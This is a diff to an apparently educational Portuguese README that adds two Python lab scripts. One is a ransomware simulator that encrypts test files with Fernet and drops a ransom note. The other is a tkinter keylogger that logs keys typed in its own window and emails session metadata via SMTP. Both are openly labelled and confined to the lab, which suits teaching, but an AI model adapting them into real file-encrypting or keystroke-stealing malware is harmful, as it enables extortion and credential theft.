@@ -41,13 +41,192 @@ Ao concluir este projeto, o objetivo é:
 
 <a id="ransomware"></a>
 ## 🔒︎ Ransomware 
-
 Ransomware é um tipo de malware que sequestra dados, geralmente criptografando arquivos da vítima, e exige pagamento para restaurá-los. 
+
+```python
+
+from pathlib import Path
+from cryptography.fernet import Fernet
+
+PASTA = Path("laboratorio_ransomware")
+PASTA.mkdir(exist_ok=True)
+
+CHAVE_FILE = Path("chave.key")
+
+# Criar arquivos de teste
+for i in range(1, 4):
+    arquivo = PASTA / f"documento_{i}.txt"
+    if not arquivo.exists():
+        arquivo.write_text(
+            f"Conteudo confidencial de teste {i}",
+            encoding="utf-8"
+        )
+
+# Gerar ou carregar chave
+if CHAVE_FILE.exists():
+    chave = CHAVE_FILE.read_bytes()
+else:
+    chave = Fernet.generate_key()
+    CHAVE_FILE.write_bytes(chave)
+
+fernet = Fernet(chave)
+
+def criptografar():
+    for arquivo in PASTA.glob("*.txt"):
+        if arquivo.name == "LEIA-ME.txt":
+            continue
+
+        conteudo = arquivo.read_bytes()
+        criptografado = fernet.encrypt(conteudo)
+
+        destino = arquivo.with_suffix(".enc")
+        destino.write_bytes(criptografado)
+
+        print(f"[+] Criptografado: {arquivo.name}")
+
+    mensagem = """
+    SIMULACAO DE RANSOMWARE
+
+    Seus arquivos de teste foram criptografados.
+
+    Este e um laboratorio educacional.
+    Nenhum pagamento e necessario.
+
+    Utilize a chave local para recuperar os arquivos.
+    """
+
+    (PASTA / "LEIA-ME.txt").write_text(
+        mensagem, encoding="utf-8"
+    )
+
+    print("[+] Mensagem de resgate criada.")
+
+def descriptografar():
+    for arquivo in PASTA.glob("*.enc"):
+        conteudo = arquivo.read_bytes()
+        original = fernet.decrypt(conteudo)
+
+        destino = arquivo.with_suffix(".recuperado.txt")
+        destino.write_bytes(original)
+
+        print(f"[+] Recuperado: {destino.name}")
+
+while True:
+    print("\n=== RANSOMWARE SIMULADO ===")
+    print("1 - Criptografar")
+    print("2 - Descriptografar")
+    print("3 - Sair")
+
+    opcao = input("Escolha: ")
+
+    if opcao == "1":
+        criptografar()
+    elif opcao == "2":
+        descriptografar()
+    elif opcao == "3":
+        break
+    else:
+        print("Opcao invalida.")
+```
 
 <a id="keylogger"></a>
 ## ⌨ Keylogger 
-
 Keylogger é um programa que registra as teclas digitadas pelo usuário. 
+
+```python
+
+import tkinter as tk
+from datetime import datetime
+from pathlib import Path
+from email.message import EmailMessage
+import smtplib
+import os
+
+LOG = Path("teclas.txt")
+total_teclas = 0
+inicio = datetime.now()
+
+def registrar_tecla(event):
+    global total_teclas
+
+    total_teclas += 1
+
+    horario = datetime.now().strftime("%H:%M:%S")
+    tecla = event.keysym
+
+    with LOG.open("a", encoding="utf-8") as arquivo:
+        arquivo.write(f"[{horario}] {tecla}\n")
+
+    contador.config(text=f"Eventos registrados: {total_teclas}")
+
+def enviar_relatorio():
+    # Envia somente metadados da sessão,
+    # nunca o conteúdo das teclas capturadas.
+    remetente = os.getenv("EMAIL_REMETENTE")
+    destinatario = os.getenv("EMAIL_DESTINATARIO")
+    senha = os.getenv("EMAIL_SENHA")
+
+    if not all([remetente, destinatario, senha]):
+        print("[!] Configuração de e-mail ausente.")
+        return
+
+    mensagem = EmailMessage()
+    mensagem["Subject"] = "Relatorio do laboratorio"
+    mensagem["From"] = remetente
+    mensagem["To"] = destinatario
+
+    mensagem.set_content(
+        f"Inicio: {inicio}\n"
+        f"Fim: {datetime.now()}\n"
+        f"Eventos registrados: {total_teclas}\n"
+        "Nenhuma tecla foi enviada."
+    )
+
+    with smtplib.SMTP_SSL("smtp.gmail.com", 465) as servidor:
+        servidor.login(remetente, senha)
+        servidor.send_message(mensagem)
+
+    print("[+] Relatorio enviado.")
+
+def finalizar():
+    janela.destroy()
+
+janela = tk.Tk()
+janela.title("Keylogger Educacional")
+janela.geometry("450x250")
+
+tk.Label(
+    janela,
+    text="Laboratorio de captura de teclado",
+    font=("Arial", 14)
+).pack(pady=10)
+
+tk.Label(
+    janela,
+    text="A captura ocorre somente nesta janela."
+).pack()
+
+entrada = tk.Entry(janela, width=45)
+entrada.pack(pady=15)
+
+entrada.bind("<Key>", registrar_tecla)
+
+contador = tk.Label(
+    janela,
+    text="Eventos registrados: 0"
+)
+contador.pack(pady=5)
+
+tk.Button(
+    janela,
+    text="Encerrar sessão",
+    command=lambda: (enviar_relatorio(), finalizar())
+).pack(pady=15)
+
+janela.protocol("WM_DELETE_WINDOW", finalizar)
+
+janela.mainloop()
+```
 
 <a id="defesa"></a>
 ## 🛡 Reflexão sobre Defesa
